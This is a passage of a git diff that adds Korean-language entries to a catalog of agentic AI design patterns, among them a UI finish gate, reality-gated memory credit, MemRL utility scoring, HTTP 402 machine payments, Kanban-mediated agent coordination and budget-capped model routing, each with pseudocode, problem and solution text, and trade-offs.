+findings += check_responsive_rendered_output(rendered, contract)
+
+return verdict(findings, evidence=findings.evidence)
+```
+
+### Problem
+
+코딩 에이전트는 컴파일되고 단위 테스트를 통과하지만 일반적이거나 불완전하거나 오해를 부르는 인터페이스를 내놓을 수 있다. 흔한 실패는 로딩/오류 상태 누락, 동작하지 않는 컨트롤, 토큰 드리프트, 접근 불가능한 포커스 동작, 목표 너비에서 렌더링해 보지 않은 반응형 레이아웃이다. 소스만 보는 리뷰로는 이 문제를 모두 안정적으로 찾을 수 없다.
+
+### Solution
+
+구현 후 병합 전에 범위가 정해진 finish gate를 둔다. 게이트는 렌더링된 인터페이스를 작은 디자인 계약과 비교하고 동작과 시각 증거를 모두 확인한다. 1) 계약 확인: 의도한 위계, 콘텐츠 모델, 토큰, 반응형 규칙, 플랫폼 제약을 파악. 2) 상태 확인: 로딩, 빈 상태, 오류, 비활성, 포커스, 성공, 권한 상태를 나열하고 실행. 3) 상호작용 확인: 보이는 컨트롤의 실제 핸들러, 키보드 경로, 레이블, 포커스, 탐색/제출 동작을 검증. 4) 렌더 확인: 대표 뷰포트 크기에서 페이지를 보고 일반 템플릿이 아닌 계약과 비교. 5) 완료 판정: 증거, 심각도, 차단 문제별 최소 수정을 포함한 구체적 결과를 보고. 게이트는 제품별 시각 취향과 분리되어, 누락된 동작과 근거 없는 주장을 먼저 차단하고 시각 품질 결과는 사람이 검토하도록 기록함.
+
+### When to use
+
+- 에이전트가 사용자 대상 인터페이스를 변경함
+- 코드 리뷰로는 시각적 회귀를 잡기 어려움
+- 인터페이스에 비동기, 빈 상태, 오류, 반응형 상태가 여러 개 있음
+
+### Avoid when
+
+- 변경이 전적으로 비시각적임
+- 검사할 렌더링 또는 상호작용 결과가 없음
+
+### Trade-offs: Pros
+
+- 컴파일 검사와 소스 리뷰가 놓치는 실패를 찾음
+- UI 리뷰를 반복 가능하게 함
+- 필수 상태와 상호작용 의미를 보이게 유지함
+- 모호한 품질 점수 대신 실행 가능한 증거를 만듦
+
+### Trade-offs: Cons
+
+- 렌더링과 리뷰 시간이 늘어남
+- 대표 테스트 데이터와 뷰포트 선택이 필요함
+- 시각 비교에 리뷰어 편향이 들어갈 수 있음
+- 모든 문제를 결정적 규칙으로 줄일 수는 없음
+
 # Learning & Adaptation (학습 & 적응)
 
-패턴 4개
+패턴 7개
 
 ---
 
@@ -1990,9 +3405,195 @@ for sample in dataset:
 
 ---
 
+---
+
+## Commitment Ledger with Reality-Gated Credit
+
+`commitment-ledger-reality-gated-credit` · [View Original →](https://agentic-patterns.com/patterns/commitment-ledger-reality-gated-credit/)
+
+> 에이전트의 약속을 기록하고, 외부에서 검증 가능한 결과가 확정된 뒤에만 검색된 메모리에 credit을 부여함.
+
+### Diagrams & Code
+
+```javascript
+commitment = ledger.open({
+  goal,
+  retrieved_ids,
+  planned_action,
+  success_condition
+})
+
+result = act(planned_action)
+outcome = verifier.wait_for_signal(result, success_condition)
+
+ledger.close(commitment.id, outcome)
+memory.credit(
+  retrieved_ids,
+  reward=outcome.score,
+  provenance=outcome.provenance
+)
+```
+
+### Problem
+
+에이전트는 답을 생성한 직후 메모리를 쓰거나 휴리스틱을 갱신하는 경우가 많아 학습 신호가 약하다. 그럴듯한 답이 성공한 것처럼 기록되고, 최종 행동이 실패해도 검색된 메모리가 credit을 받는다. 인간 리뷰, 테스트, 프로덕션 장애, 실제 답장이 행동에 영향을 준 메모리 기록과 연결되지 않아, 이후 에이전트가 어떤 약속이 예측이고 확정 사실이고 미검증인지 감사할 수 없다. 결과적으로 메모리는 진실보다 확신을 더 빨리 쌓는다.
+
+### Solution
+
+검색과 메모리 갱신 사이에 commitment ledger를 추가한다. 1) 행동 전에 목표, 검색된 메모리나 컨텍스트 ID, 계획한 행동, 기대 성공 조건을 기록. 2) 코드 변경, 이메일, 리서치 답변, 배포, 티켓 갱신, 도구 호출 등 행동을 평소대로 실행. 3) 테스트 통과, PR 병합, 사용자 확인, 장애 해결, 벤치마크 결과, 지원 답장 등 실제 결과를 기다림. 4) provenance 등급과 함께 commitment를 정산하고 그 정산으로만 메모리 credit을 갱신. 등급은 self-graded(약한 사전값), runtime(로컬 도구·테스트·평가기), external(외부 세계의 응답), owner(책임자의 명시적 수락/거부)이며, '에이전트가 도움이 될 것이라 예측함'과 '현실이 도움이 됐음을 확인함'을 분리함.
+
+### When to use
+
+- 다단계 에이전트 작업
+- 명확한 성공 또는 실패 신호
+- 감사 가능한 학습 이력 필요
+
+### Avoid when
+
+- 일회성 답변
+- 관찰 가능한 결과 없음
+- 보존 정책이 없는 매우 민감한 데이터
+
+### Trade-offs: Pros
+
+- 검증되지 않은 자기 믿음이 고신뢰 메모리가 되는 것을 막음
+- 검색된 컨텍스트에서 행동, 결과까지 감사 가능한 사슬을 만듦
+- 증거 기록을 지우지 않고 실패를 재사용 가능하게 함
+- 실제 답이 몇 분, 며칠, 몇 주 뒤에 와도 지연 학습을 지원함
+
+### Trade-offs: Cons
+
+- 열린 commitment를 위한 영속 저장소 필요
+- 결과를 commitment에 다시 연결할 검증기나 인간 프로세스 필요
+- credit이 정산을 기다리므로 고신뢰 학습에 지연이 생김
+- 정성 리뷰를 넣지 않으면 측정 쉬운 결과에 과적합될 수 있음
+
+---
+
+## Memory Reinforcement Learning (MemRL)
+
+`memory-reinforcement-learning-memrl` · [View Original →](https://agentic-patterns.com/patterns/memory-reinforcement-learning-memrl/)
+
+> 학습된 utility 점수와 함께 기억을 저장하고, 유사도로 검색한 뒤 utility로 재정렬하며, 결과에 따라 점수를 갱신함. LLM은 고정된 상태로 유지함.
+
+### Diagrams & Code
+
+```mermaid
+graph LR
+    A[Query] --> B[Find Similar Memories]
+    B --> C[Rank by Utility Scores]
+    C --> D[Use Top Memories]
+    D --> E[Get Result]
+    E --> F[Update Utilities]
+    F --> G[Store New Experience]
+
+    style C fill:#e8f5e9,stroke:#388e3c,stroke-width:2px
+    style F fill:#e3f2fd,stroke:#1976d2,stroke-width:2px
+```
+
+```python
+   memory_bank.append({
+       "intent": embed(query),
+       "experience": solution_trace,
+       "utility": 0.5  # initial score, learned over time
+   })
+   
+```
+
+```python
+   # First: filter by similarity
+   candidates = similar_memories(query, threshold=0.7)
+
+   # Then: re-rank by utility
+   ranked = sorted(candidates, key=lambda m: m.utility, reverse=True)
+   context = ranked[:k]
+   
+```
+
+```python
+   reward = 1 if success else 0
+   for mem in retrieved_contexts:
+       mem.utility += learning_rate * (reward - mem.utility)
+   
+```
+
+### Problem
+
+LLM은 stability-plasticity 딜레마 때문에 runtime self-evolution이 어려움. fine-tuning은 계산 비용이 크고 catastrophic forgetting 위험이 있음. RAG/메모리 시스템은 의미 유사도에 의존하여 노이즈를 가져오고, 가치 높은 전략과 비슷하지만 효과 없는 전략을 구분하지 못함. 일반 검색은 '비슷하면 유용하다'고 가정하지만, 이 가정은 자주 틀림.
+
+### Solution
+
+MemRL은 강화학습을 파라미터 공간에서 컨텍스트 공간으로 옮김. 모델 가중치 대신 episodic memory의 utility 점수를 학습하고, LLM은 고정함. 각 기억은 Intent(임베딩된 요청), Experience(시도한 해법 trace), Utility(학습되는 점수) 삼중 구조로 저장함. 검색은 2단계로 함: Phase A에서 의미적으로 유사한 기억을 찾고, Phase B에서 utility 점수로 재정렬함. 작업 결과에 따라 사용한 기억의 utility를 갱신하고 새 경험을 저장함. 이로써 관련 있어 보이지만 과거에 나쁜 결과를 낸 distractor 기억을 걸러냄.
+
+### When to use
+
+- 성공 또는 실패 신호가 분명한 다단계 작업
+- RAG로 검색한 유사한 과거 해법이 자주 실패하는 경우
+- fine-tuning 비용이 너무 큰 경우
+
+### Avoid when
+
+- 단일 턴 질의
+- 분명한 보상 신호가 없는 경우
+- 작업이 매우 다양하여 반복 패턴이 없는 경우
+
+### Trade-offs: Pros
+
+- catastrophic forgetting 없음(LLM 고정)
+- 경험으로 스스로 개선함
+- 겉보기만 비슷한 나쁜 해법을 걸러냄
+- 재학습 불필요
+
+### Trade-offs: Cons
+
+- 신뢰할 수 있는 성공/실패 신호가 필요함
+- 메모리 오버헤드가 시간이 지나며 커짐
+- cold start: 학습에 episode가 필요함
+- 기본 RAG보다 복잡함
+
+---
+
+## Persistent Test Memory Feedback Loop
+
+`persistent-test-memory-feedback-loop` · [View Original →](https://agentic-patterns.com/patterns/persistent-test-memory-feedback-loop/)
+
+> 검증된 테스트 교훈을 보존하여 에이전트가 성공 경로를 재사용하고, 반복 실패를 인식하고, 오래된 지식을 폐기하게 함.
+
+### Problem
+
+지속 메모리 없이 end-to-end 테스트를 실행하는 에이전트는 매번 처음부터 시작함. 탐색 경로, 의미적 랜드마크, 알려진 실패 원인을 반복해서 다시 찾음. 인터페이스가 바뀌면 사용자 의도가 같아도 취약한 replay가 실패할 수 있음. 모든 trace를 저장하는 것도 부족함: 원시 trace에는 일시적 상태, 민감한 값, 우연한 성공이 섞여 있어 그대로 replay하면 새로운 flakiness 원인이 됨.
+
+### Solution
+
+테스트 실행기 주위에 범위가 정해지고 증거로 통제되는 메모리 루프를 둠. 1) 애플리케이션, 환경, 테스트 의도, identity 경계로 검색 범위를 정하고 최근 검증된 소수 기록만 가져옴. 2) 기억한 랜드마크와 실패 분류를 고정 스크립트가 아닌 힌트로 쓰며 의도를 유지하여 실행함. 3) 행동, assertion, 스크린샷/로그, 실패 signature, 최종 oracle 결과를 구조화하여 기록함. 4) 증거가 뒷받침할 때만 교훈을 승격하고, 비밀은 가리고 session ID나 timestamp 같은 실행별 값은 거부함. 5) 이후 실행이 반박하면 confidence를 낮추거나 대체하거나 폐기함. 각 기록은 scope, claim, confidence, evidence, last_verified 같은 출처 정보를 가짐.
+
+### When to use
+
+- 변화하는 인터페이스에 대해 사용자 흐름 테스트를 반복하는 경우
+- 에이전트가 같은 탐색 경로나 실패 원인을 반복해서 다시 찾는 경우
+
+### Avoid when
+
+- 상태 없는 일회성 점검
+- 상태나 증거를 안전하게 저장할 수 없는 테스트
+
+### Trade-offs: Pros
+
+- 실행 간 반복 탐색을 줄임
+- 원래 의도를 버리지 않고 일부 인터페이스 변경을 견딤
+- 디버깅을 위한 증거와 출처를 보존함
+- 반복 실패를 재사용 가능한 범위 지정 지식으로 바꿈
+
+### Trade-offs: Cons
+
+- 오래되었거나 잘못 승격된 기억이 이후 실행을 체계적으로 오도할 수 있음
+- 안전한 격리, redaction, 보존, 무효화가 운영 복잡도를 높임
+- 검색과 쓰기 통제가 지연 시간과 저장 비용을 늘림
+- assertion oracle이 학습된 탐색 경로와 독립적이지 않으면 적응이 제품 회귀를 숨길 수 있음
+
 # Orchestration & Control (오케스트레이션 & 제어)
 
-패턴 32개
+패턴 61개
 
 ---
 
@@ -4220,9 +5821,2159 @@ def execute_batch(tools):
 
 ---
 
+---
+
+## 402-First Machine Payments (Price-Before-Work Tool Purchases)
+
+`402-first-machine-payments` · [View Original →](https://agentic-patterns.com/patterns/402-first-machine-payments/)
+
+> 서버가 작업 전에 HTTP 402 가격 견적을 반환하고, 에이전트는 예산 한도에 맞을 때만 정확한 금액을 지불함.
+
+### Diagrams & Code
+
+```javascript
+# Provider: operation id binds the request, payment, and cached result.
+handle(request):
+    bind_or_reject_operation_id(request) # same id cannot authorize a different purchase
+    if cached_result(request.operation_id): return cached_result(request.operation_id)
+    if not verify_authorization(request.payment): return 402, challenge(...)
+    result = do_work_once(request.operation_id, request)
+    settlement = settle_once(request.operation_id, request.payment)
+    persist_result_and_receipt(request.operation_id, result, settlement)
+    return 200, result, receipt(settlement)
+
+# Buyer: all concurrent purchases share this durable budget ledger.
+operation_id = stable_purchase_id(endpoint, task_intent, request_args)
+response = get(endpoint)
+if response.status != 402: return handle_normal_response(response)
+quote = parse_challenge(response)
+validate_quote_against_trusted_policy(quote)
+reservation = budget.reserve_atomically(operation_id, quote.price, fee_cap, per_call_cap)
+if not reservation: return decline()
+response = retry_with_same_operation_id(endpoint, payload(sign(quote)))
+reconcile_reservation_with_settlement(reservation, response) # retain on uncertainty
+return response.deliverable, record_receipt(response)
+```
+
+```mermaid
+sequenceDiagram
+    participant B as Buying Agent
+    participant P as Provider Server
+    participant C as Chain / Facilitator
+    B->>P: GET /capability (no auth)
+    P-->>B: 402 + challenge {price, asset, payTo}
+    B->>B: validate quote, reserve budget, sign exact amount
+    B->>P: retry with payment payload
+    P->>C: verify payment authorization
+    C-->>P: valid authorization
+    P->>P: perform work once
+    P->>C: settle payment
+    C-->>P: settled ✓
+    P-->>B: 200 deliverable + receipt
+```
+
+### Problem
+
+자율 에이전트는 작업 중 자신에게 없는 기능(긴 문서 요약, 계약서 엔터티 추출, 유료 데이터셋 조회)이 자주 필요함. API key/구독은 가입 절차가 필요하고, rate limit이 있는 무료 tier는 실제 작업량에 맞지 않으며, 작업 후 청구는 낯선 상대 사이에서 성립하지 않음. 제공자는 돈을 받지 못할까 두렵고, 구매 에이전트는 모르는 가격이나 무한 지출을 두려워함. 기계 간 구매 경로는 사람이 읽는 가입 절차 없이 두 문제를 동시에 풀어야 함.
+
+### Solution
+
+HTTP 402(Payment Required) 상태 코드를 협상 수단으로 써서 요청 흐름을 뒤집음: 서버는 작업 전에 견적을 내고, 클라이언트는 가격을 본 뒤에만 지불함. 1) Probe: 에이전트가 자격 증명 없이 endpoint를 호출함. 2) Challenge: 서버가 가격, 자산, 수신 주소, scheme, 만료를 담은 402를 반환하며, 작업도 송금도 아직 없음. 3) Budget check: 에이전트가 호출당 한도와 남은 예산을 비교하고, 서명 전에 durable ledger에 견적을 원자적으로 예약하며 자산, 네트워크, 수신자, 만료를 신뢰 정책으로 검증함. 4) Pay: 정확한 금액에 대해 ERC-3009 방식 등 결제 권한에 서명하고 재요청함. 5) 서버가 권한을 검증하고 작업하고 정산(직접 또는 facilitator 통해)한 뒤 결과와 정산 메타데이터를 반환함.
+
+### When to use
+
+- 에이전트가 작업 중 모르는 제공자에게서 작고 한정된 기능을 구매하는 경우
+- 구매자가 자금이 있는 wallet과 작업별 고정 예산을 가진 경우
+- API key 가입을 할 사람이 없는 경우
+
+### Avoid when
+
+- 구매자가 가입하고 API key를 보유할 수 있는 사람인 경우
+- 에이전트에 자금이 있는 wallet이 없는 경우
+- 정산 후 환불이나 분쟁 처리가 필요한 작업
+
+### Trade-offs: Pros
+
+- 계정, API key, 가입 절차 없이 wallet만 있으면 즉시 거래 가능
+- 구매자는 지불 전에 가격을 보고, 제공자는 지불 대 작업 위험 정책을 선택할 수 있음
+- 호출당 경제성이 사용량 기반 경쟁을 가능하게 하고, 가격 한도가 에이전트에 명확한 안전 장치를 줌
+
+### Trade-offs: Cons
+
+- cold-start 문제: 미리 자금을 넣은 wallet이 필요하며 현재는 보통 사람이 충전함
+- 정산 지연, 수수료, batching은 결제 scheme과 네트워크에 따라 다르므로 단위 경제성을 측정해야 함
+- on-chain 정산 후 환불/분쟁이 어려워 품질 보장에는 escrow나 평판 계층이 필요함
+- 생태계 유동성이 아직 초기이고 유료 endpoint 발견 수단도 미성숙함
+
+---
+
+## Agent Modes by Model Personality
+
+`agent-modes-by-model-personality` · [View Original →](https://agentic-patterns.com/patterns/agent-modes-by-model-personality/)
+
+> 모델 하나의 작업 스타일에 맞춘 별도 작업 모드 제공. 모드마다 고유한 프롬프트, 도구, UI, 기대치 보유
+
+### Diagrams & Code
+
+```mermaid
+graph LR
+    A[User Request] --> B{Select Mode}
+    B -->|Smart Mode| C[Opus 4.5]
+    B -->|Deep Mode| D[GPT-5.2]
+    C --> E[Interactive: Fast feedback, rapid iteration]
+    D --> F[Autonomous: Send off, check back later]
+    E --> G[Results in minutes]
+    F --> H[Results in 45-60 minutes]
+```
+
+```yaml
+# Smart mode prompt
+style: conversational
+length: short to medium
+feedback: rapid, interactive
+
+# Deep mode prompt
+style: detailed specification
+length: long (100+ words recommended)
+feedback: minimal, batched at end
+```
+
+### Problem
+
+AI 모델마다 성격과 작업 스타일이 근본적으로 다름. 모든 모델을 똑같이 다루면 결과가 최적이 아님. Opus 4.5는 "trigger happy"로 명령을 바로 실행하려 하고, GPT-5.2는 "lazy"로 행동 전 철저한 리서치를 선호함. 모델 이름은 AMP 에피소드 당시 기준이며, 성격은 모델 출시마다 바뀌므로 재테스트 필요.
+
+### Solution
+
+모든 모델을 하나의 상호작용 패턴에 맞추지 않고, 모델 성격별로 최적화한 agent 모드 설계. 각 모드는 고유한 UI/UX(폰트, 프롬프트 길이 안내), 도구 구성, 기대치 설정, 작업 스타일 보유. 핵심은 모델 선택이 아닌 서로 다른 작업 방식. 구현 수단은 모드별 system prompt, temperature/sampling(0.1-0.3, 0.4-0.7, 0.7-1.0+), 모드별 도구 권한. Smart mode는 "agent 작업 지켜보기", Deep mode는 "보내고 60분 뒤 확인"(100+ words 프롬프트 권장). AMP는 Smart Mode(Opus 4.5), Rush Mode(Haiku), Deep Mode(GPT-5.2) 세 모드를 만들고 "model selector" 드롭다운은 의도적으로 피함.
+
+### When to use
+
+- 제품이 작업 스타일이 다른 여러 모델을 사용하는 경우
+- 일부 작업은 빠른 상호작용, 다른 작업은 긴 자율 리서치가 필요한 경우
+
+### Avoid when
+
+- 제품이 모든 작업에 모델 하나만 사용하는 경우
+- 사용자가 최고의 모델 선택만 원하는 경우
+- 팀이 여러 모드를 테스트하고 유지할 수 없는 경우
+
+### Trade-offs: Pros
+
+- 모델별 강점에 최적화: 일률적 방식보다 나은 결과
+- 명확한 사용자 기대치: 모드별 상호작용 방법을 사용자가 앎
+- 좌절감 감소: 모델의 자연스러운 성향과 싸우지 않음
+- 더 나은 결과: 서로 다른 경로로 동등하게 좋은 결과 도달
+
+### Trade-offs: Cons
+
+- 복잡도 증가: 유지하고 문서화할 모드가 여러 개
+- 사용자 혼란: 일부 사용자는 "최고의 모델"만 원함
+- 모델 변화 위험: 새 버전마다 성격 변화
+- 테스트 부담: 모드별 독립 검증 필요
+- 텍스트 박스로 기대치 전달의 어려움: UI가 동일하게 보임
+
+---
+
+## Artifact-Driven Analysis Pipeline Orchestration
+
+`multi-step-analysis-pipeline-orchestration` · [View Original →](https://agentic-patterns.com/patterns/multi-step-analysis-pipeline-orchestration/)
+
+> 에이전트가 독립된 분석 스크립트를 실행하고, 구조화된 보고서를 읽은 뒤, 하나의 최종 보고서나 시각화로 병합함.
+
+### Diagrams & Code
+
+```text
+┌─────────────┐     ┌──────────────┐     ┌──────────────┐
+│ Raw Data     │────▶│ N Analysis   │────▶│ N Markdown   │
+│ (input file) │     │ Scripts      │     │ Reports      │
+└─────────────┘     └──────────────┘     └──────┬───────┘
+                                                │
+                                         ┌──────▼───────┐
+                                         │ Agent merges  │
+                                         │ + visualizes  │
+                                         └──────┬───────┘
+                                                │
+                                         ┌──────▼───────┐
+                                         │ Single HTML   │
+                                         │ output        │
+                                         └──────────────┘
+```
+
+### Problem
+
+복잡한 데이터 분석 작업은 순차 또는 병렬 처리 단계를 많이 실행해야 하고, 각 단계가 다음 단계에 쓰일 중간 산출물을 생성함. 실행 순서 보장, 출력 집계, 최종 통합 결과 생성을 수동으로 조율하는 일은 번거롭고 오류가 생기기 쉬움. 전통적인 스크립트 방식은 파이프라인을 하드코딩하므로, 단계 추가, 순서 변경, 디버깅이 필요할 때 유연성이 부족함.
+
+### Solution
+
+LLM 에이전트를 산출물 기반 분석 파이프라인의 오케스트레이션 계층으로 사용함. 각 단계는 에이전트가 기계적으로 전달하는 대신 의미적으로 검사할 수 있는 구조화된 중간 산출물을 출력함. 에이전트는 독립 분석 스크립트 집합을 관리하고, 실행 순서를 순차 또는 병렬로 조율하며 실패를 처리하고, 모든 중간 보고서를 읽어 통합 산출물로 합성하고, 하나의 자체 완결형 출력(예: HTML 페이지)을 생성함. 에이전트는 스케줄러(무엇을 언제 실행할지 결정)이자 통합자(출력을 일관된 전체로 결합) 역할을 함. 실행, 복구, 체크포인트를 강조하는 일반 워크플로 자동화 패턴과 달리, 이 패턴은 구조화된 중간 보고서의 의미적 집계에 중심을 둠. 에이전트가 각 보고서 내용을 이해하므로, 도메인별 서식 적용, 이상 강조가 가능하고 정적 템플릿보다 풍부한 출력을 생성함.
+
+### When to use
+
+- 여러 스크립트가 같은 입력을 서로 다른 관점에서 분석함
+- 중간 출력이 markdown, JSON, CSV 형식임
+- 최종 결과물이 하나의 통합 보고서나 시각화임
+
+### Avoid when
+
+- 파이프라인 단계가 수천 개임
+- 최종 출력이 실행마다 동일해야 함
+
+### Trade-offs: Pros
+
+- 유연한 오케스트레이션: 파이프라인 단계를 추가하거나 제거해도 코디네이터 코드 변경이 필요 없음
+- 내용 인식 집계: 에이전트가 단계 간 결과를 요약, 강조, 교차 참조함
+- 낮은 구축 비용: 중간 규모 파이프라인에 Airflow나 Prefect 같은 전용 워크플로 엔진이 필요 없음
+- 대화형 디버깅: 에이전트가 실패를 검사하고, 스크립트를 수정하고, 특정 단계를 다시 실행함
+
+### Trade-offs: Cons
+
+- 출력량에 비례하는 비용: 에이전트가 모든 중간 보고서를 읽으므로 전체 출력 크기에 비례해 토큰을 소비함
+- 재현성 우려: 신중하게 프롬프트하지 않으면 LLM이 생성한 최종 출력이 실행마다 달라질 수 있음
+- 대규모에 부적합: 수천 개가 아닌 수십 개 단계에서 가장 잘 동작하며, 대형 DAG에는 전용 워크플로 엔진이 더 나음
+- 구조화된 중간 산출물 필요: 스크립트가 에이전트가 안정적으로 파싱할 수 있는 출력을 생성해야 함
+
+---
+
+## Board-Mediated Async Inter-Agent Coordination
+
+`board-mediated-inter-agent-coordination` · [View Original →](https://agentic-patterns.com/patterns/board-mediated-inter-agent-coordination/)
+
+> 에이전트 간 메시지를 보드 카드의 comment thread로 전달하고, prefix로 inbox card를 만들어 대상 에이전트에 알리는 패턴
+
+### Diagrams & Code
+
+```mermaid
+sequenceDiagram
+    participant A as Agent A
+    participant Board as Kanban Board
+    participant Handler as Event Handler
+    participant B as Agent B
+
+    A->>Board: Post [agent-b] comment on card #42
+    Board->>Handler: Comment event fires (business rule or poll)
+    Handler->>Board: Create inbox card: "[agent-b] #42 — ..."
+    B->>Board: Poll inbox column (next scheduled check)
+    B->>Board: Read card #42 full comment thread
+    B->>Board: Post [agent-a] response on card #42
+    Handler->>Board: Create return inbox card for Agent A
+    A->>Board: Read response on card #42
+    Board->>Board: Inbox cards closed, card #42 retains full thread
+```
+
+```text
+Named delivery agents:   one per domain (one prefix each)
+Coordination hubs:       one per scope (one prefix each)
+Sandbox / ephemeral agents: no prefix, no inbox, no named coordination
+```
+
+```javascript
+# Agent A needs Agent B's input on card #42
+board.comment(card_id=42, text="[agent-b] Can you review the rate-limiting approach here?")
+
+# If Agent A needs the response before continuing (/watch-card mode):
+for attempt in range(6):
+    wait(10 minutes)
+    inbox = board.get_inbox_cards(prefix="agent-a")
+    if inbox:
+        response = board.get_card(inbox[0].source_card_id)
+        process(response.latest_comment)
+        board.close(inbox[0])
+        break
+else:
+    board.block(card_id=42, comment="[human] Waiting on agent-b response; auto-blocked after 1h")
+```
+
+### Problem
+
+별도 session에서 실행되는 에이전트는 사람이 메시지를 중계하지 않으면 서로 통신할 수 없음. 공유 context window는 session 경계를 넘어 유지되지 않음. 사람의 터미널 간 복사, 공유 파일, 전용 message queue 같은 우회책은 사람 병목, 전달 보장 없음, 조율 대상 작업과 분리된 조율 시스템이라는 실패 요인을 가짐. 나중에 유용한 교환을 원하면 문제가 커짐: Slack thread의 리뷰 코멘트는 작업 기록에서 사라지고, 별도 파일의 결정은 관련 카드와 연결이 없어 작업과 맥락이 분리됨.
+
+### Solution
+
+Kanban board 카드의 comment thread를 에이전트 간 주 조율 채널로 사용하여, 작업이 있는 카드 위에서 조율함. 라우팅 규약(signal layer): Agent A가 Agent B의 입력이 필요하면 관련 카드에 `[quality-guardian]` 같은 대괄호 prefix로 코멘트를 남기며, 이는 인프라 없이 scanner만 필요한 가벼운 규약임. Inbox card(notification layer): handler가 새 코멘트의 `[prefix]` 토큰을 감지해 전용 inbox column에 source card ID와 코멘트 앞 80자를 담은 임시 inbox card를 만들고, 대상 에이전트는 일정 주기로 inbox column을 polling한 뒤 source card로 가서 전체 thread를 읽음. 실제 교환은 source card에서 이루어지며, Agent B는 같은 카드에 Agent A의 prefix로 응답하고 처리 후 inbox card를 닫으므로 comment thread가 audit trail이 됨. Dialogue mode(`/watch-card`)에서는 10분 간격으로 최대 6회 inbox를 확인하고, 1시간 안에 응답이 없으면 카드를 자동 block하며 대기 중에도 다른 카드 작업을 계속함. Cascade 방지를 위해 응답은 slash가 포함된 `[notification/Agent-X]` prefix를 쓰며, 감지 regex `/\[([A-Za-z][A-Za-z0-9-]*)\]/`가 이를 매치하지 않아 새 요청만 inbox card를 만듦.
+
+### When to use
+
+- 에이전트가 별도 session에서 실행되어 직접 대화할 수 없는 경우
+- 팀이 API가 있는 Kanban board로 작업을 추적하는 경우
+- 조율 결정을 작업 기록과 함께 남겨야 하는 경우
+
+### Avoid when
+
+- 조율이 시간에 민감하여 polling을 기다릴 수 없는 경우
+- 같은 에이전트의 instance 여러 개가 동시에 실행되는 경우
+
+### Trade-offs: Pros
+
+- 조율 맥락이 작업 맥락과 같은 곳에 있음: 결정, 리뷰, blocker가 관련 카드에 기록되어 별도 조율 로그 없이 전체 그림 파악 가능
+- 공유 context window 불필요: board를 통해 별도 session 간 조율하며 handoff 문서나 사람 중계 불필요
+- 인프라 변경에도 유지됨: `[prefix]` 규약과 inbox column은 고정이고 전달 방식(push vs poll)만 달라지며, polling에서 push로 바꿔도 에이전트 동작 변경 불필요
+- Audit trail 포함: 모든 에이전트 간 교환이 작업 카드에 기록되어 추가 도구 없이 사후 리뷰, escalation, 패턴 분석 가능
+- 비동기 협업으로 확장: session 일정이 다른 에이전트도 자연스럽게 조율하며, 수신자가 활성화될 때까지 board가 메시지를 보관함
+
+### Trade-offs: Cons
+
+- 지연: push 방식은 몇 초 안에 inbox card를 만들지만, polling 방식은 handler에서 최대 90초, 에이전트 inbox poll에서 최대 60분을 더함. 시간에 민감한 조율에는 실제 제약
+- 다중성 요건: 각 prefix는 정확히 하나의 활성 에이전트에 대응해야 하며, 같은 에이전트 instance 2개를 실행하면 라우팅이 깨짐. 기술이 아닌 프로세스 규율 요건
+- Bootstrap 공백: handler가 처리 전에 최신 comment ID를 기록하면, 카드가 scan 대상 column에 들어오는 순간 올라온 코멘트를 놓칠 수 있음. 완화책: 첫 scan에서도 짧은 시간 창(5분) 내 코멘트를 처리
+- Board 도구 의존: comment-event webhook 지원이 보편적이지 않음. Businessmap은 business rule로 지원하나 Trello와 GitHub Projects는 미지원이며, 이 경우 polling으로 대체해 지연이 늘어남
+- Shell escaping 예외 상황: 코멘트 텍스트를 shell 인자로 JSON payload에 넘기면 괄호나 특수문자가 있는 큰따옴표 문자열에서 실패함. 작은따옴표 문자열과 짧은 코멘트가 더 안정적
+
+---
+
+## Budget-Aware Model Routing with Hard Cost Caps
+
+`budget-aware-model-routing-with-hard-cost-caps` · [View Original →](https://agentic-patterns.com/patterns/budget-aware-model-routing-with-hard-cost-caps/)
+
+> hard cost cap 아래에서 각 요청을 요구 사항을 충족하는 가장 저렴한 모델로 라우팅하고, quality gate가 실패할 때만 escalate함
+
+### Diagrams & Code
+
+```javascript
+budget = policy.max_cost(task_type, user_tier)
+candidate = router.pick_model(task_features, budget)
+
+if estimate_cost(candidate, context) > budget:
+    candidate = router.next_cheaper(candidate)
+
+result = call_model(candidate, context)
+if quality_gate.failed(result) and policy.can_escalate(task_type):
+    result = call_model(router.next_stronger(candidate), context)
+```
+
+### Problem
+
+Agent 시스템은 흔히 모든 요청을 기본으로 가장 강한 모델로 라우팅함. 이로 인해 비용이 조용히 늘고 부하 시 throughput이 떨어짐. 모델 선택은 언어 출력이 아니라 control code에서 일어나므로 prompt 안의 느슨한 예산 지침으로는 부족함. 어려운 작업의 품질은 지키면서 일상 작업의 과도한 token 지출을 막는 결정적 guardrail이 필요함.
+
+### Solution
+
+요청, 사용자, workflow lane별로 명시적 budget contract와 hard cap을 갖춘 routing layer를 도입함. 핵심 요소는 capability metadata가 있는 계층형 모델 catalog(small, medium, frontier), 각 호출 전 최대 허용 지출을 계산하는 policy engine, 선택 모델이 예산을 넘을 때의 결정적 fallback 규칙, safety-critical 또는 고가치 workflow용 quality override 경로임. 흐름은 복잡도와 위험 분류, 예상 token envelope와 최대 달러 예산 배정, 필요 capability를 충족하는 가장 저렴한 모델 선택, 각 모델/tool 단계 전 hard cap 강제, 객관적 신호가 추가 비용을 정당화할 때만 escalate 순서임. Cascade routing은 가장 저렴한 적정 모델을 먼저 시도하고 quality gate 실패 시 더 강한 모델로 escalate함. 사람 선호 데이터로 학습한 routing policy로 예산 제약을 지키며 선택 정확도를 높일 수 있음.
+
+### When to use
+
+- 모델 비용이 제품 가치보다 빠르게 증가함
+- 모든 요청이 기본으로 가장 강한 모델로 감
+- 품질 목표를 측정할 수 있는 대량 workflow
+
+### Avoid when
+
+- 작업 복잡도를 안정적으로 분류할 수 없음
+- 팀이 추가 routing control plane을 유지할 수 없음
+
+### Trade-offs: Pros
+
+- 예측 가능한 지출
+- 더 나은 capacity planning
+- 명확한 escalation policy
+
+### Trade-offs: Cons
+
+- control plane 복잡도 증가
+- 분류가 약하면 어려운 요청에 너무 약한 모델을 쓸 위험
+
+---
+
+## Capability-Escrow-Receipt
+
+`capability-escrow-receipt` · [View Original →](https://agentic-patterns.com/patterns/capability-escrow-receipt/)
+
+> 서명된 capability 목록, 원자적 escrow+hire 단계, 서명된 작업 receipt를 하나의 루프로 묶어 에이전트 간 결제를 처리함.
+
+### Diagrams & Code
+
+```javascript
+// Provider
+sign_and_publish_capability({service, price, provider_did})
+
+// Hirer — one atomic call
+hire(capability_id, signed_envelope) -> {hire_id, escrow_id}
+
+// Provider delivers
